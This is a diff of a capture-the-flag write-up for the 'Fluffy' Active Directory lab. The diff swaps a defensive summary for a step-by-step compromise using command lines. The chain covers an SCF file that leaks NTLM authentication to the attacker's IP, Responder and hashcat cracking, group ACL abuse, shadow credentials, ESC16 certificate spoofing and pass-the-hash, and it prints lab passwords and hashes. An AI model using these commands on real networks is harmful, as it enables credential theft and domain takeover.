@@ -12,31 +12,191 @@ tags: [Active Directory, AD CS, SMB]
 
 ## Starting point
 
-Fluffy began with a standard domain account. An authenticated directory query identified service accounts for certificate services, LDAP, and remote management. That query established which services were present. The first additional credential documented in my notes came from activity on a writable SMB share.
+Fluffy begins with provided credentials [Assumed Breach] 
 
-## What the share exposed
 
-The share allowed a low-privilege user to place content that triggered an outbound Windows authentication attempt when another user browsed it. The resulting NTLMv2 challenge-response was captured, and the lab notes record recovery of the second user's password. These were two separate observations. The captured response itself was not the plaintext password.
+```bash
+ j.fleischman / J0elTHEM4n1990!
+```
 
-For a defender, the share permissions and outbound authentication policy each matter. Restricting who can write to a commonly browsed folder reduces who can affect its visitors. Limiting outbound SMB to approved destinations reduces where those visitors can send authentication traffic.
+We will start with nmap 
 
-## Where directory permissions mattered
+```bash
+$ nmap -sC -sV -oA nmap/scan <MAHINE IP>
 
-The report records a change in membership of a service-accounts group, followed by a change to the key credentials of the certificate-services account. Those are useful points to audit separately. One changes who belongs to a group. The other changes which credentials an account can use to authenticate.
+  53/tcp open domain Simple DNS Plus
+  80/tcp open http Microsoft IIS httpd 10.0
+  88/tcp open kerberos-sec Microsoft Windows Kerberos
+  445/tcp open microsoft-ds?
+  636/tcp open ssl/ldap Microsoft Windows Active Directory LDAP [fluffy.htb] [DC01.fluffy.htb]
+  5985/tcp open http Microsoft HTTPAPI httpd 2.0
 
-Review delegated rights on both the group and its service accounts. For a retest, compare group membership and registered key credentials against their approved values and confirm that routine users cannot modify either.
+```
 
-## The certificate authority finding
+## 1. NTLMv2 Capture — SCF File via Writable SMB Share
 
-The report identifies **ESC16** on the enterprise certificate authority. The security concern is the binding between an issued certificate and the directory account it represents. In this lab, changes to account identity information and the CA configuration allowed certificate authentication to resolve to the domain Administrator identity.
+```bash
+# Start Responder
+sudo responder -I tun0 -wv
 
-Web enrollment was disabled on the CA. Enrollment over RPC was still available. A review limited to the web enrollment interface would therefore have missed a relevant part of the deployment.
+# Create SCF file
+cat > @steal.scf << 'EOF'
+[Shell]
+Command=2
+IconFile=\\<YOUR_TUN0_IP>\share\icon.ico
+[Taskbar]
+Command=ToggleDesktop
+EOF
 
-## Outcome and lessons
+# Upload to IT share
+smbclient //10.129.8.202/IT -U 'fluffy.htb/j.fleischman%<password>'
+smb: \> put @steal.scf
 
-The report ends with administrator-level remote access. The widest impact came from several permissions crossing boundaries between ordinary users, service identities, and the certificate authority.
+# Crack captured NTLMv2 hash
+hashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt
+```
 
-- **File services:** Review write access on shared folders and check where client systems are permitted to authenticate.
-- **Directory services:** Audit service-group membership, key-credential changes, and changes to user principal names. Preserve the sequence and timestamps during an investigation.
-- **Certificate services:** Review certificate-to-account binding with the CA and domain administrators. Verify the identity a certificate maps to during retesting.
-- **Evidence quality:** Record time synchronization, the enrollment interface, and the account identity observed at authentication. These details helped distinguish environmental errors from evidence of the underlying finding.
+**Result:** `p.agila:prometheusx-303`
+
+---
+
+## 2. ACL Abuse — GenericWrite on Service Accounts Group
+
+```bash
+# p.agila has GenericWrite over Service Accounts group
+# Add j.fleischman as member
+net rpc group addmem "Service Accounts" "j.fleischman" \
+  -U "fluffy.htb"/"p.agila"%"prometheusx-303" \
+  -S "DC01.fluffy.htb"
+
+# Verify membership
+net rpc group members "Service Accounts" \
+  -U "fluffy.htb"/"p.agila"%"prometheusx-303" \
+  -S "DC01.fluffy.htb"
+```
+
+**Result:** `j.fleischman` now member of `Service Accounts`
+**Why it matters:** Service Accounts group has `GenericWrite` over `ca_svc`
+
+---
+
+## 3. Shadow Credentials Attack — ca_svc
+
+```bash
+# Service Accounts has GenericWrite over ca_svc
+# certipy shadow auto handles full chain
+certipy shadow auto -u j.fleischman@fluffy.htb \
+  -p 'J0elTHEM4n1990!' \
+  -account ca_svc \
+  -dc-ip 10.129.8.202
+```
+
+**Result:**
+- `ca_svc` NT hash: `ca0f4f9e9eb8a092addf53bb03fc98c8`
+- TGT saved to: `ca_svc.ccache`
+
+---
+
+## 4. ADCS Enumeration
+
+```bash
+certipy-ad find -u ca_svc@fluffy.htb \
+  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
+  -dc-ip 10.129.8.202 \
+  -vulnerable -stdout
+```
+
+**Findings:**
+- CA Name: `fluffy-DC01-CA`
+- CA Host: `DC01.fluffy.htb`
+- Vulnerability: **ESC16** — UPN spoofing via certificate enrollment
+- Web Enrollment: Disabled (must use RPC)
+
+---
+
+## 5. ESC16 — UPN Spoofing to Administrator
+
+> [!warning] Critical Step
+> You MUST restore ca_svc's UPN before running `certipy auth`.
+> If ca_svc still has `administrator@fluffy.htb` as UPN when you auth,
+> the KDC finds two accounts with the same UPN and throws a mismatch error.
+
+```bash
+# Step 1 — Spoof ca_svc UPN to administrator
+certipy-ad account -u 'ca_svc@fluffy.htb' \
+  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
+  -dc-ip 10.129.8.202 \
+  -user 'ca_svc' \
+  -upn 'administrator@fluffy.htb' update
+
+# Step 2 — Request cert as ca_svc (SAN embeds administrator@fluffy.htb)
+export KRB5CCNAME=ca_svc.ccache
+certipy-ad req -u 'ca_svc@fluffy.htb' \
+  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
+  -dc-ip 10.129.8.202 \
+  -target DC01.fluffy.htb \
+  -ca 'fluffy-DC01-CA' \
+  -template 'User' -k
+
+# Step 3 — RESTORE UPN (do this before auth!)
+certipy-ad account -u 'ca_svc@fluffy.htb' \
+  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
+  -dc-ip 10.129.8.202 \
+  -user 'ca_svc' \
+  -upn 'ca_svc@fluffy.htb' update
+
+# Step 4 — Authenticate with cert to get Administrator NT hash
+certipy-ad auth -pfx administrator.pfx \
+  -dc-ip 10.129.8.202 \
+  -username administrator \
+  -domain fluffy.htb
+```
+
+**Result:** `administrator` NT hash
+
+---
+
+## 7. Domain Admin — PTH
+
+```bash
+# WinRM
+evil-winrm -i 10.129.8.202 -u administrator -H <NTHASH>
+
+# PSExec
+impacket-psexec administrator@10.129.8.202 -hashes :<NTHASH>
+```
+
+---
+
+## Attack Path
+
+```
+j.fleischman (initial creds)
+        │
+        │  Writable IT share → SCF file → Responder
+        ▼
+p.agila : prometheusx-303
+        │
+        │  GenericWrite on Service Accounts group
+        ▼
+j.fleischman ∈ Service Accounts
+        │
+        │  GenericWrite on ca_svc → Shadow Credentials (pywhisker/certipy)
+        ▼
+ca_svc NT hash: ca0f4f9e9eb8a092addf53bb03fc98c8
+        │
+        │  ESC16 — UPN spoofing via ADCS cert enrollment
+        ▼
+administrator.pfx (SAN: administrator@fluffy.htb)
+        │
+        │  certipy auth → PKINIT
+        ▼
+Administrator NT hash → PWNED
+```
+
+---
+
+## Key Lessons
+
+> Always restore the spoofed account's UPN **before** running `certipy auth`.
+> The KDC cannot resolve a cert to a user if two accounts share the same UPN.
